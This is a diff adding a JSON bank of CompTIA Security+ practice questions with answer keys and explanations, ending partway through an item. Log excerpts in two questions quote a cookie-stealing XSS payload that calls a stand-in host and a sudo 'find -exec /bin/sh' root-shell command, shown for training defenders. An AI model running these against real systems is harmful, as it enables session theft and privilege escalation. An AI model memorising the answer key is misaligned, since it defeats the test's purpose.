@@ -1,0 +1,898 @@
+{
+  "titulo": "CompTIA Security+ Practice Tests G — Test 2",
+  "procedencia": "Udemy — CompTIA Security+ Practice Tests G",
+  "descripcion": "Batería de práctica 2 para la preparación del examen CompTIA Security+.",
+  "preguntas": [
+    {
+      "pregunta": "A team wants a control that stops an attack from succeeding, such as a locked door. Which control function is in use?",
+      "opciones": [
+        "A preventive control",
+        "A detective control",
+        "A corrective control",
+        "A deterrent control"
+      ],
+      "respuesta": 0,
+      "explicacion": "A control that stops an attack is preventive; detective identifies, corrective restores, and deterrent discourages. Reference: CompTIA Security+ SY0-701 objective 1.1."
+    },
+    {
+      "pregunta": "Which control function identifies an incident in progress, such as an alarm or a log alert?",
+      "opciones": [
+        "A directive control",
+        "A detective control",
+        "A preventive control",
+        "A corrective control"
+      ],
+      "respuesta": 1,
+      "explicacion": "A control that identifies an incident is detective; preventive stops, corrective restores, and directive instructs. Reference: CompTIA Security+ SY0-701 objective 1.1."
+    },
+    {
+      "pregunta": "Infusion pumps at a hospital run an embedded OS with a known flaw that the manufacturer will not patch for six months, and the pumps must stay in clinical use. The CISO needs a safeguard that lowers the risk during those six months. Which action BEST meets the requirement?",
+      "opciones": [
+        "Load a community-built firmware image on the pumps that already includes a fix for the flaw",
+        "Move the pumps onto an isolated VLAN whose ACL permits traffic to the pump management server",
+        "Add the pumps to the monthly patch cycle so the vendor fix is installed once it is released",
+        "Record the flaw in the risk register as accepted until the manufacturer ships the official patch"
+      ],
+      "respuesta": 1,
+      "explicacion": "When a flaw cannot be remediated yet, a compensating control such as network isolation reduces exposure while the system keeps running. Unofficial firmware creates new risk, a future patch slot does nothing today, and acceptance adds no protection. Reference: CompTIA Security+ SY0-701 objective 1.1."
+    },
+    {
+      "pregunta": "Which element of the CIA triad ensures information is accessible to authorized users when needed?",
+      "opciones": [
+        "Confidentiality",
+        "Integrity",
+        "Non-repudiation",
+        "Availability"
+      ],
+      "respuesta": 3,
+      "explicacion": "Availability ensures timely access; confidentiality is secrecy, integrity is accuracy, and non-repudiation prevents denial. Reference: CompTIA Security+ SY0-701 objective 1.2."
+    },
+    {
+      "pregunta": "An online retailer suspects that a copy of its customer database is leaking through a partner or an insider, but it does not know which. The security lead wants an alert if any record from that database is ever used outside the company. Which deception technique BEST meets the requirement?",
+      "opciones": [
+        "Seed the database with fake customer records whose unique email addresses are monitored for mail",
+        "Deploy a honeypot that imitates the database server on the internal network and alerts on logins",
+        "Build a honeynet of decoy servers in the screened subnet to record how outside attackers operate",
+        "Place a decoy file named Customer_Export on the file server and alert whenever someone opens it"
+      ],
+      "respuesta": 0,
+      "explicacion": "Honeytokens are fake data planted in a real dataset so any later use of that data raises an alert, which fits a leak whose path is unknown. Honeypots, honeynets and honeyfiles detect interaction with decoys inside the environment, not use of stolen records elsewhere. Reference: CompTIA Security+ SY0-701 objective 1.2."
+    },
+    {
+      "pregunta": "At a freight broker, a developer asks to apply a vendor hotfix to the production payroll database at 2 p.m. on a Tuesday. The hotfix fixes a slow report, not a security flaw, and it has not been tested anywhere. Following change management practice, what should the change manager do?",
+      "opciones": [
+        "Approve it today as an emergency change, since the hotfix was supplied by the database vendor",
+        "Approve it today on condition that the developer watches the database logs during the install",
+        "Schedule it for the approved maintenance window after staging tests and a documented backout plan",
+        "Reject the request and tell the developer to take the slow report up with the vendor support desk"
+      ],
+      "respuesta": 2,
+      "explicacion": "Change management routes a non-urgent fix through testing, impact analysis, a backout plan and an approved maintenance window. The emergency path is for urgent issues, live monitoring is not a substitute for testing, and refusing a valid change ignores the business need. Reference: CompTIA Security+ SY0-701 objective 1.3."
+    },
+    {
+      "pregunta": "Which change-management element is the prepared plan to reverse a change if it fails?",
+      "opciones": [
+        "An impact analysis",
+        "A standard operating procedure",
+        "A backout plan",
+        "A maintenance window"
+      ],
+      "respuesta": 2,
+      "explicacion": "The plan to reverse a change is the backout plan; the others schedule, assess and standardize. Reference: CompTIA Security+ SY0-701 objective 1.3."
+    },
+    {
+      "pregunta": "Every second, a payment processor signs thousands of transactions, and auditors require its signing keys to live in FIPS-validated, tamper-resistant hardware. Twelve application servers must share the same keys over the network. Which solution BEST meets these requirements?",
+      "opciones": [
+        "Store a copy of the signing keys in the trusted platform module built into each application server",
+        "Keep the signing keys in a software key store encrypted with each server's own service credentials",
+        "Lodge the signing keys with an escrow agent that releases them to the servers when they are needed",
+        "Deploy a clustered pair of network-attached hardware security modules that the servers call to sign"
+      ],
+      "respuesta": 3,
+      "explicacion": "A network HSM cluster stores keys in validated tamper-resistant hardware and serves high-volume cryptographic operations to many servers. A TPM is per-device, a software store is not hardware, and escrow is a recovery arrangement, not a signing platform. Reference: CompTIA Security+ SY0-701 objective 1.4."
+    },
+    {
+      "pregunta": "Field engineers at a seismic survey company carry laptops with full-disk encryption, and the laptops often boot with no network connection. The security team wants the disk key released at boot when the firmware and bootloader measurements match a known-good state, so a tampered boot chain leaves the disk locked. Which approach BEST meets the requirement?",
+      "opciones": [
+        "Keep the disk key in a network HSM that releases it after the laptop authenticates over VPN",
+        "Require users to type a long pre-boot passphrase that unlocks the disk key before the OS loads",
+        "Seal the disk key to each laptop's TPM so it is released when the measured boot values match",
+        "Hold the recovery key in escrow with IT and read it to the engineer when they call the help desk"
+      ],
+      "respuesta": 2,
+      "explicacion": "A TPM can seal a key to measured boot values, releasing it offline when the boot chain is unchanged and withholding it after tampering. A network HSM needs connectivity, a passphrase does not measure the boot chain, and escrow only supports recovery. Reference: CompTIA Security+ SY0-701 objective 1.4."
+    },
+    {
+      "pregunta": "The DLP tool at a defense contractor reports no keyword or file-type violations, yet an engineer has posted dozens of JPEG holiday photos to a personal blog. Each file is about 40 MB, while the same camera model normally produces JPEGs of about 4 MB. Which explanation BEST fits the evidence?",
+      "opciones": [
+        "The blog platform added a visible copyright watermark to each photo before it was published",
+        "Additional data has been hidden inside the image files using steganography to evade the DLP",
+        "The upload client applied lossless compression to each photo before sending it to the blog",
+        "The DLP tool hashed each photo during inspection, which added the digest to the saved files"
+      ],
+      "respuesta": 1,
+      "explicacion": "Image files that pass DLP content checks but are many times their normal size point to steganography concealing data inside them. Watermarks, compression and hashing do not account for a tenfold size increase. Reference: CompTIA Security+ SY0-701 objective 1.4."
+    },
+    {
+      "pregunta": "Which threat actor is typically the best-funded, conducting espionage on behalf of a government?",
+      "opciones": [
+        "A hacktivist",
+        "A lone insider",
+        "A nation-state actor",
+        "An unskilled attacker"
+      ],
+      "respuesta": 2,
+      "explicacion": "A nation-state actor is best-resourced for espionage; the others are less funded or internal. Reference: CompTIA Security+ SY0-701 objective 2.1."
+    },
+    {
+      "pregunta": "An employee plugs in a found USB drive that silently installs malware. Which threat vector is in use?",
+      "opciones": [
+        "A supply chain vector",
+        "A default credential vector",
+        "An open service port",
+        "A removable media vector"
+      ],
+      "respuesta": 3,
+      "explicacion": "A planted USB is a removable media vector; the others involve vendors, factory passwords and exposed ports. Reference: CompTIA Security+ SY0-701 objective 2.2."
+    },
+    {
+      "pregunta": "During a vulnerability scan, a hotel chain finds 60 IP cameras reachable from the internet, each accepting the manufacturer's default admin login. An off-site security contractor must keep viewing the cameras remotely. Which recommendation BEST addresses the finding?",
+      "opciones": [
+        "Set unique strong admin passwords and allow remote viewing through the contractor's VPN tunnel",
+        "Upgrade the camera firmware to the newest vendor release and keep the current remote access",
+        "Turn off remote access on every camera and have the contractor view the feeds from the hotels",
+        "Add the camera addresses to the IDS watch list so any login from the internet raises an alert"
+      ],
+      "respuesta": 0,
+      "explicacion": "Default credentials are fixed by changing them, and exposure is reduced by putting access behind a VPN, which keeps the contractor's remote view. Firmware updates leave the password in place, disabling access breaks the requirement, and IDS alerts only detect. Reference: CompTIA Security+ SY0-701 objective 2.5."
+    },
+    {
+      "pregunta": "Which social-engineering technique invents a believable scenario to extract information from a target?",
+      "opciones": [
+        "Dumpster diving",
+        "Pretexting",
+        "Baiting",
+        "Shoulder surfing"
+      ],
+      "respuesta": 1,
+      "explicacion": "Inventing a scenario is pretexting; dumpster diving scavenges discarded material, baiting tempts with planted media and shoulder surfing peeks at a screen. Reference: CompTIA Security+ SY0-701 objective 2.2."
+    },
+    {
+      "pregunta": "Over two weeks, EDR at three regional electricity cooperatives flags the same malware dropper. Proxy logs at all three show the infected hosts loaded a script from the genuine website of an industry association for utility engineers minutes before infection, and mail filters found no related phishing. Which conclusion and response BEST fit the evidence?",
+      "opciones": [
+        "A watering-hole attack through the association site; block the site and alert the association and peers",
+        "A spear-phishing campaign against utility engineers; quarantine recent external emails with attachments",
+        "A compromise of the EDR vendor's update channel; remove the EDR agent from every affected workstation",
+        "A typosquatting campaign against the sector; register lookalike versions of the cooperatives' domains"
+      ],
+      "respuesta": 0,
+      "explicacion": "Multiple victims in one industry infected after loading content from a site they all trust is a watering-hole attack, so the response is to block the site and notify the site owner and peers. The evidence rules out phishing, typosquatting and an EDR compromise. Reference: CompTIA Security+ SY0-701 objective 2.2."
+    },
+    {
+      "pregunta": "Staff at a law firm keep receiving invoices that link to lookalike domains such as lexcounsel-partners.com instead of the real supplier lexcounselpartners.com, and the attackers register a new domain each week. The firm wants a technical control that stops users from loading these sites whichever domain is used next. Which control BEST meets the requirement?",
+      "opciones": [
+        "Add each lookalike domain to the email gateway blocklist as soon as a user reports a message",
+        "Publish SPF, DKIM and DMARC records for the firm's own domain to stop spoofed sender addresses",
+        "Use DNS filtering that blocks newly registered and lookalike domains for all users of the firm",
+        "Run quarterly awareness sessions that show staff how to spot misspelled supplier domain names"
+      ],
+      "respuesta": 2,
+      "explicacion": "Typosquatting relies on fresh lookalike domains, so DNS filtering that blocks newly registered and similar domains stops users reaching them whichever name is used. Blocklists react too late, email authentication protects the firm's own domain, and training is not a technical block. Reference: CompTIA Security+ SY0-701 objective 2.2."
+    },
+    {
+      "pregunta": "A web server log at a ticketing site shows: GET /search?q=%3Cscript%3Efetch('https://cdn-stat.example.net/c?'+document.cookie)%3C/script%3E 200. The search page echoes the q value back in its results. Which change BEST fixes the root cause in the application?",
+      "opciones": [
+        "Switch the search database calls to parameterized queries with bound input values",
+        "Set the Secure flag on the session cookie so browsers send it over HTTPS connections",
+        "Raise the site's TLS configuration to version 1.3 with forward-secret cipher suites",
+        "Validate the q value and encode it as HTML before writing it into the results page"
+      ],
+      "respuesta": 3,
+      "explicacion": "The log shows a reflected cross-site scripting payload that steals cookies, and the root fix is input validation plus output encoding where the value is rendered. Parameterized queries address SQL injection, and cookie flags or TLS settings do not stop injected script running. Reference: CompTIA Security+ SY0-701 objective 2.3."
+    },
+    {
+      "pregunta": "A gift-card API at an online bookstore checks a card's balance in one database call, then deducts the purchase in a second call. Logs show a single $50 card redeemed for five $40 orders within 30 milliseconds, all from parallel requests. Which fix BEST addresses the root cause?",
+      "opciones": [
+        "Rate-limit the redemption API to ten requests per minute for each client IP address",
+        "Validate that each gift-card number matches the expected format before processing it",
+        "Encrypt the gift-card balance column in the database using AES-256 at rest",
+        "Make the check and deduction one atomic transaction that locks the card record"
+      ],
+      "respuesta": 3,
+      "explicacion": "Several parallel redemptions passing one balance check is a TOCTOU race condition, fixed by making check and deduction atomic with a lock. Rate limits, format validation and encryption do not remove the timing gap. Reference: CompTIA Security+ SY0-701 objective 2.3."
+    },
+    {
+      "pregunta": "Field-sales staff use company-owned Android tablets enrolled in MDM. An audit finds three tablets running a modified copy of the CRM app downloaded from a web forum. The company wants to prevent this while still pushing the official CRM app to the tablets. Which MDM control BEST meets the requirement?",
+      "opciones": [
+        "Require full-device encryption on every tablet before it can sync with the CRM backend service",
+        "Block installation from unknown sources and deliver approved apps through the managed app store",
+        "Enable remote wipe so a tablet found running unapproved apps can be erased by the help desk",
+        "Enforce a six-digit screen-lock PIN with a short idle timeout on each of the sales tablets"
+      ],
+      "respuesta": 1,
+      "explicacion": "The risk came from sideloading, so the fitting control blocks installs from unknown sources and distributes approved apps through the managed store. Encryption, remote wipe and screen locks protect the device in other ways but do not stop sideloaded apps. Reference: CompTIA Security+ SY0-701 objective 2.3."
+    },
+    {
+      "pregunta": "Which vulnerability is a flaw unknown to the vendor for which no patch is yet available?",
+      "opciones": [
+        "An end-of-life flaw",
+        "A misconfiguration",
+        "A weak password",
+        "A zero-day vulnerability"
+      ],
+      "respuesta": 3,
+      "explicacion": "An unknown, unpatched flaw is a zero-day; the others are unsupported software, errors and weak secrets. Reference: CompTIA Security+ SY0-701 objective 2.3."
+    },
+    {
+      "pregunta": "In a university lab, the access switch logs: ARP: 10.20.0.1 moved from 00:1a:2b:3c:4d:5e to 00:0c:29:aa:bb:cc. Several workstations now map the gateway address to the second MAC, and users report browser certificate warnings on sites that worked an hour ago. Which conclusion BEST fits?",
+      "opciones": [
+        "A host on the segment is poisoning ARP caches to sit on-path between users and the gateway",
+        "The DHCP server leased the gateway address to a new laptop, causing a routine IP conflict",
+        "The gateway failed over to its standby router, which answers ARP with its own hardware MAC",
+        "A rogue DNS server is returning false addresses for the websites the students are visiting"
+      ],
+      "respuesta": 0,
+      "explicacion": "A gateway IP that moves to a different MAC, followed by certificate warnings, is the signature of ARP poisoning used for an on-path attack. An IP conflict, router failover or rogue DNS server would not produce both the ARP change and the interception warnings. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "Between 01:00 and 01:40 a council's identity provider logged one failed sign-in for each of 2,300 different staff accounts, all from one hosting provider's address range, and no account reached the lockout threshold of five. A legacy app's debug log shows every attempt used the password Autumn2026!. Which attack is this, and which control BEST counters it?",
+      "opciones": [
+        "A brute-force attack on each account; lower the lockout threshold from five failures to three",
+        "A rainbow-table attack on stored hashes; add a unique salt to every stored password hash",
+        "Password spraying across many accounts; require MFA and block common or seasonal passwords",
+        "A pass-the-hash attack on the directory; disable NTLM and enforce Kerberos authentication"
+      ],
+      "respuesta": 2,
+      "explicacion": "One guess per account with a single seasonal password, kept under the lockout threshold, is password spraying. MFA and banned-password lists counter it, while lockout tuning, salting and NTLM changes target brute force, offline cracking and hash replay. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "On a build server at an aerospace parts maker, the auth log shows: jsmith : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/find . -exec /bin/sh \\; and a root shell opened seconds later. The sudoers file lets jsmith run find as root for log cleanup. Which conclusion and fix BEST fit?",
+      "opciones": [
+        "jsmith brute-forced the root password; lock root after five failed sign-in attempts",
+        "jsmith abused a sudo-allowed binary to spawn a root shell; replace the rule with a fixed script",
+        "A buffer overflow in find granted root; patch findutils to the vendor's most recent release",
+        "jsmith copied root's SSH key into /tmp; delete the key file and rotate all root SSH keys now"
+      ],
+      "respuesta": 1,
+      "explicacion": "The log shows privilege escalation by abusing a binary that sudo allows to run as root, using its -exec feature to start a shell. The fix is to narrow the sudo rule; password guessing, overflows and SSH keys are not supported by the evidence. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "The web log for a document portal at a property management firm shows a GET request to the /download endpoint whose file parameter contains three encoded sequences that each climb one directory level and end at the system password file; the response was HTTP 200 with 1843 bytes. Normal downloads from that endpoint return PDF files of 50 KB or more. Which conclusion and response BEST fit this entry?",
+      "opciones": [
+        "A SQL injection attempt was made; switch the file lookup to parameterized database queries",
+        "A traversal attempt was made and blocked; add the source address to the monitoring watch list",
+        "A command injection attempt was made; strip shell metacharacters from the file parameter",
+        "A directory traversal succeeded; canonicalize the path and confine it to the download folder"
+      ],
+      "respuesta": 3,
+      "explicacion": "The encoded ../ sequences and a 200 response of system-file size show directory traversal that succeeded, so the fix is to canonicalize the requested path and keep it inside the download directory. The entry is not SQL or command injection, and the status and size argue against a blocked attempt. Reference: CompTIA Security+ SY0-701 objective 2.3."
+    },
+    {
+      "pregunta": "An insurer's penetration test report states that a test client negotiated TLS 1.0 with a CBC cipher suite on the customer portal, although the portal also supports TLS 1.3. The testers flagged it as a downgrade risk. Which remediation BEST addresses the finding?",
+      "opciones": [
+        "Disable TLS 1.0 and 1.1 and weak cipher suites on the server so older offers are refused",
+        "Replace the portal certificate with one that uses a 4096-bit RSA key from the same CA",
+        "Add an HSTS header so browsers load the portal over HTTPS rather than over plain HTTP",
+        "Shorten the TLS session lifetime so that session keys are renegotiated more frequently"
+      ],
+      "respuesta": 0,
+      "explicacion": "A downgrade attack works only if the server still accepts weak protocol versions, so disabling TLS 1.0/1.1 and weak ciphers removes it. Larger keys, HSTS and shorter sessions do not stop the server agreeing to the weak protocol. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "At 09:10 the SOC at a pharmaceutical company confirms that a compromised research file server is still uploading large encrypted archives to an unknown cloud storage account. Legal has asked that evidence be preserved. Which action should the incident handler take FIRST?",
+      "opciones": [
+        "Power the server off at once so the upload stops and the attacker loses the connection",
+        "Isolate the server from the network using EDR containment while leaving it powered on",
+        "Reimage the server from the gold baseline so the attacker's tools are removed quickly",
+        "Start a full forensic disk image of the server before making any change to the network"
+      ],
+      "respuesta": 1,
+      "explicacion": "With exfiltration in progress and evidence to preserve, the first step is containment that keeps the host powered: network isolation. Powering off and reimaging destroy evidence, and imaging before containment lets the theft continue. Reference: CompTIA Security+ SY0-701 objective 4.8."
+    },
+    {
+      "pregunta": "Which type of malware lies dormant until a specific date or condition triggers its payload?",
+      "opciones": [
+        "Spyware",
+        "Bloatware",
+        "A logic bomb",
+        "A cryptominer"
+      ],
+      "respuesta": 2,
+      "explicacion": "Malware that waits for a trigger is a logic bomb; spyware watches activity, bloatware clutters a system and a cryptominer mines coins. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "Software is silently collecting a user's browsing data and sending it to a remote host. Which malware is responsible?",
+      "opciones": [
+        "A logic bomb",
+        "Bloatware",
+        "A botnet agent",
+        "Spyware"
+      ],
+      "respuesta": 3,
+      "explicacion": "Covertly collecting and exfiltrating activity is spyware; a logic bomb triggers on events, bloatware is unwanted pre-installed software and a botnet agent takes remote commands. Reference: CompTIA Security+ SY0-701 objective 2.4."
+    },
+    {
+      "pregunta": "A media streaming startup builds its cloud network from version-controlled infrastructure-as-code templates. An audit finds a security group allowing SSH from 0.0.0.0/0 that appears in no template; an engineer added it through the web console during an outage last month. Which action BEST corrects the issue and prevents recurrence?",
+      "opciones": [
+        "Delete the rule in the console and email engineers a reminder to avoid making console changes",
+        "Add the SSH rule to the template so the code in the repository matches the live environment",
+        "Reapply the templates to remove the drift and route changes through the pipeline with drift checks",
+        "Rebuild the SSH hosts by hand in a new account so the templates stop governing those servers"
+      ],
+      "respuesta": 2,
+      "explicacion": "IaC keeps infrastructure consistent only if the code stays authoritative, so the drift should be reverted by reapplying templates and future changes forced through the pipeline with drift detection. Reminders do not enforce, codifying the rule approves the risk, and manual builds abandon IaC. Reference: CompTIA Security+ SY0-701 objective 3.1."
+    },
+    {
+      "pregunta": "Which approach packages an application with its dependencies so it runs consistently across hosts?",
+      "opciones": [
+        "Infrastructure as code",
+        "Containerization",
+        "A monolithic install",
+        "Segmentation"
+      ],
+      "respuesta": 1,
+      "explicacion": "Bundling an app with dependencies is containerization; infrastructure as code defines infrastructure in files, a monolithic install runs as one unit and segmentation divides a network into zones. Reference: CompTIA Security+ SY0-701 objective 3.1."
+    },
+    {
+      "pregunta": "PLCs at a water utility run firmware the vendor no longer updates, and the SCADA network currently sits on the same flat network as the corporate office LAN. Replacing the PLCs is budgeted for 2028. Which change BEST reduces the risk in the meantime?",
+      "opciones": [
+        "Install endpoint detection agents on each PLC so suspicious activity is reported to the SOC",
+        "Move the HMI software to a public cloud platform so operators can reach it from any location",
+        "Segment the SCADA network behind a firewall that allows the historian and engineering flows",
+        "Run weekly authenticated vulnerability scans against the PLCs to track the open weaknesses"
+      ],
+      "respuesta": 2,
+      "explicacion": "Unpatchable ICS/SCADA devices are protected mainly by segmentation that restricts traffic to required flows. PLCs cannot host EDR agents, cloud-hosting the HMI widens exposure, and scanning reports risk without reducing it. Reference: CompTIA Security+ SY0-701 objective 3.1."
+    },
+    {
+      "pregunta": "Which system type runs with strict timing guarantees, common in medical and avionics devices?",
+      "opciones": [
+        "A general-purpose server operating system",
+        "A hypervisor",
+        "A container runtime",
+        "A real-time operating system (RTOS)"
+      ],
+      "respuesta": 3,
+      "explicacion": "Strict timing guarantees define an RTOS; the others prioritize features, virtualization and packaging. Reference: CompTIA Security+ SY0-701 objective 3.1."
+    },
+    {
+      "pregunta": "Next month a university will launch a public admissions portal. The web servers must be reachable from the internet, and they must query a database of applicant records holding passport numbers and grades. Which placement BEST protects the applicant data?",
+      "opciones": [
+        "Place the web servers and the database server together in the screened subnet for low latency",
+        "Place the web servers and the database server on the internal LAN behind port forwarding rules",
+        "Place the web servers on the internal LAN and put the database server inside the screened subnet",
+        "Place the web servers in the screened subnet and keep the database internal, open to their port"
+      ],
+      "respuesta": 3,
+      "explicacion": "A screened subnet holds the internet-facing web tier, and the sensitive database stays on the internal network reachable from the web servers on one port. Co-locating, forwarding into the LAN or inverting the tiers all expose the data. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "A ticketing website places a load balancer in front of four web servers, each of which stores login sessions in its own memory. Since go-live, customers are randomly returned to the login page partway through checkout. Which change BEST resolves the problem while keeping all four servers active?",
+      "opciones": [
+        "Enable session persistence on the load balancer so each user stays on the same server",
+        "Change the scheduling method from round robin to least connections across the servers",
+        "Switch to an active-passive pair so a single web server handles all customer traffic",
+        "Raise the session timeout on every web server from 20 minutes to 60 minutes of idle"
+      ],
+      "respuesta": 0,
+      "explicacion": "Sessions held in local memory are lost when the load balancer moves a user to another server, so persistence (sticky sessions) keeps each user on one server. A different scheduling method still moves users, active-passive drops three servers, and longer timeouts do not follow the user. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "Which security appliance combines IPS, antivirus and content filtering into a single unified device?",
+      "opciones": [
+        "A network hub",
+        "A media converter",
+        "Unified threat management (UTM)",
+        "A stateless packet-filtering router"
+      ],
+      "respuesta": 2,
+      "explicacion": "Bundling several functions is UTM; a packet filter checks headers, and the others are not security devices. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "In its open-plan office, a design studio wants every wired port to admit company laptops that present a valid machine certificate, with the switch checking with a RADIUS server before the port passes traffic. Visitors who plug in should get no network access. Which configuration BEST meets this?",
+      "opciones": [
+        "802.1X port authentication using EAP-TLS, with the switch acting as authenticator to RADIUS",
+        "MAC filtering on each switch port, listing the hardware addresses of every company laptop",
+        "802.1Q trunking that tags company laptop traffic into a separate VLAN from visitor devices",
+        "Port security that locks each switch port to the first MAC address it learns after boot-up"
+      ],
+      "respuesta": 0,
+      "explicacion": "Certificate-based port authentication through RADIUS is IEEE 802.1X with EAP-TLS. MAC filtering and port security rely on spoofable addresses without certificates, and 802.1Q tagging segments traffic rather than authenticating devices. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "A secure web gateway and zero-trust access are combined, delivered from the cloud edge. Which model is in use?",
+      "opciones": [
+        "Secure Access Service Edge (SASE)",
+        "A traditional branch router",
+        "A flat trusted LAN",
+        "An air-gapped network"
+      ],
+      "respuesta": 0,
+      "explicacion": "Cloud-delivered networking plus security is SASE; the others are legacy or isolated designs. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "Which data classification applies to information that requires approval to view because its disclosure would cause severe harm?",
+      "opciones": [
+        "Private",
+        "Confidential",
+        "Sensitive",
+        "Internal business use"
+      ],
+      "respuesta": 1,
+      "explicacion": "Severe-harm information is classified confidential; private data has a limited audience, sensitive data needs protection at a lower tier and internal business use data is shared within the organization. Reference: CompTIA Security+ SY0-701 objective 3.3."
+    },
+    {
+      "pregunta": "Claims processing at a German health insurer is moving to a global SaaS provider. Its legal team says member records must stay within the European Union so they remain under EU jurisdiction. Which contract requirement BEST addresses this?",
+      "opciones": [
+        "Require AES-256 encryption at rest for all claims data stored by the SaaS provider",
+        "Require EU-located storage and processing regions and bar transfers outside the EU",
+        "Require the provider to mask member names and IDs in its non-production test systems",
+        "Require the provider to deliver an annual independent audit report on its controls"
+      ],
+      "respuesta": 1,
+      "explicacion": "Data sovereignty is about the legal jurisdiction that applies to data, so the contract must fix the geographic location of storage and processing. Encryption, masking and audit reports protect or assure the data but do not keep it in the EU. Reference: CompTIA Security+ SY0-701 objective 3.3."
+    },
+    {
+      "pregunta": "The order system at a regional distributor has a recovery time objective of 72 hours. A fully mirrored hot site is beyond the budget, and the hardware supplier quotes two weeks to deliver servers to an empty facility. Which recovery site option BEST fits these constraints?",
+      "opciones": [
+        "A hot site with real-time replication that can take over within minutes of an outage",
+        "A cold site with power and cabling, with servers ordered once a disaster is declared",
+        "A warm site with servers in place, restored from recent backups when it is activated",
+        "Offsite backup tapes with no alternate facility arranged for running the order system"
+      ],
+      "respuesta": 2,
+      "explicacion": "The 72-hour RTO rules out a cold site and tape-only recovery, and budget rules out a hot site, leaving a warm site with hardware ready and data restored from backup. Reference: CompTIA Security+ SY0-701 objective 3.4."
+    },
+    {
+      "pregunta": "Which resilience strategy spreads systems across multiple providers to survive one vendor's outage?",
+      "opciones": [
+        "A multi-cloud strategy",
+        "A single-vendor lock-in",
+        "A flat network",
+        "An air gap"
+      ],
+      "respuesta": 0,
+      "explicacion": "Using several providers is a multi-cloud strategy; the others concentrate or isolate. Reference: CompTIA Security+ SY0-701 objective 3.4."
+    },
+    {
+      "pregunta": "This quarter, a stock exchange must test its disaster recovery plan. Regulators want proof that the alternate data center can process real trading workloads, but the board will not approve any test that interrupts live trading. Which test BEST meets both conditions?",
+      "opciones": [
+        "A full failover test that switches live trading to the alternate site for one session",
+        "A tabletop exercise in which managers walk through the recovery plan step by step",
+        "A simulation in which staff role-play an outage scenario without touching systems",
+        "A parallel processing test that runs live transactions at both data centers at once"
+      ],
+      "respuesta": 3,
+      "explicacion": "Parallel processing proves the alternate site can handle real workloads while production keeps running. Failover interrupts trading, and tabletop or simulation exercises test the plan without proving the systems. Reference: CompTIA Security+ SY0-701 objective 3.4."
+    },
+    {
+      "pregunta": "Management at a garden-center chain wants its 40 branch routers linked to headquarters so that all traffic between the sites is encrypted at the network layer, whatever the application, with no VPN software installed on the store PCs. Which solution BEST meets these requirements?",
+      "opciones": [
+        "A TLS remote-access VPN client installed on each store PC that connects to the HQ gateway",
+        "IPSec site-to-site tunnels in tunnel mode between each branch router and the HQ firewall",
+        "IPSec transport mode configured between each store PC and the servers it uses at HQ",
+        "GRE tunnels between each branch router and HQ to carry all inter-site traffic as one link"
+      ],
+      "respuesta": 1,
+      "explicacion": "Site-to-site IPSec tunnel mode between routers encrypts all inter-network traffic at the network layer and is invisible to end hosts. Client VPNs and transport mode need host configuration, and GRE provides tunneling without encryption. Reference: CompTIA Security+ SY0-701 objective 3.2."
+    },
+    {
+      "pregunta": "A wireless site survey is conducted and a heat map built before deploying access points. Which activity is being performed?",
+      "opciones": [
+        "A penetration test",
+        "A risk transfer",
+        "Data tokenization",
+        "A wireless site survey"
+      ],
+      "respuesta": 3,
+      "explicacion": "Measuring coverage before deployment is a wireless site survey; the others test, shift risk and mask data. Reference: CompTIA Security+ SY0-701 objective 4.1."
+    },
+    {
+      "pregunta": "Each attorney at a law firm is to carry one phone for both work and personal use. The firm insists on owning the device so it can wipe it completely when someone leaves, and IT wants to choose a single hardware model for support. Which deployment model BEST fits?",
+      "opciones": [
+        "Corporate-owned, personally enabled (COPE) phones of one model issued by the IT team",
+        "Bring your own device (BYOD) with the firm's MDM profile added to each phone",
+        "Choose your own device (CYOD) from an approved list that attorneys select from",
+        "Corporate-owned, business-use phones with personal apps blocked by MDM policy"
+      ],
+      "respuesta": 0,
+      "explicacion": "COPE combines corporate ownership and full wipe rights with personal use on one standard device. BYOD gives up ownership, CYOD gives the user the hardware choice, and business-only devices forbid personal use. Reference: CompTIA Security+ SY0-701 objective 4.1."
+    },
+    {
+      "pregunta": "An update agent at a packaging plant downloads a new release of a vendor's HMI software and reports: Signature verification FAILED, certificate chain valid, file hash does not match signed digest. The vendor's website lists the same version number. What should the administrator do?",
+      "opciones": [
+        "Install the update, since the certificate chain is valid and the version matches the website",
+        "Re-sign the package with the plant's internal code-signing certificate and then deploy it",
+        "Turn off signature enforcement for this vendor on the agent until a corrected file is issued",
+        "Quarantine the package for analysis and obtain a fresh copy whose signature verifies cleanly"
+      ],
+      "respuesta": 3,
+      "explicacion": "Code signing proves origin and integrity; a hash mismatch means the file was altered or corrupted after signing, so it must not be installed. Quarantine it and get a copy that verifies; installing, re-signing or disabling enforcement defeats the control. Reference: CompTIA Security+ SY0-701 objective 4.1."
+    },
+    {
+      "pregunta": "Customers of a shipping firm send booking forms as Office and PDF attachments, so attachments cannot be blocked. Signature-based scanning has missed two new malicious attachments this month. The firm can accept a delivery delay of a few minutes. Which email control BEST addresses the gap?",
+      "opciones": [
+        "Update the gateway antivirus signatures every hour instead of once a day to catch new strains",
+        "Publish a DMARC policy of reject for the firm's domain to stop messages with spoofed senders",
+        "Detonate attachments in a sandbox at the gateway and release them if no malicious behavior shows",
+        "Strip all macros from Office attachments and deliver the remaining files directly to recipients"
+      ],
+      "respuesta": 2,
+      "explicacion": "Behavior-based sandbox detonation catches new malicious attachments that signatures miss, at the cost of a short delay the firm can accept. Faster signature updates still need known samples, DMARC addresses sender spoofing, and macro stripping leaves PDF threats. Reference: CompTIA Security+ SY0-701 objective 4.1."
+    },
+    {
+      "pregunta": "Two hundred hospital laptops with solid-state drives are being retired and donated to a local school, so the drives must remain usable. Patient data on them must not be recoverable. Which sanitization method BEST meets both requirements?",
+      "opciones": [
+        "Degauss each solid-state drive and record the serial numbers on a disposal certificate",
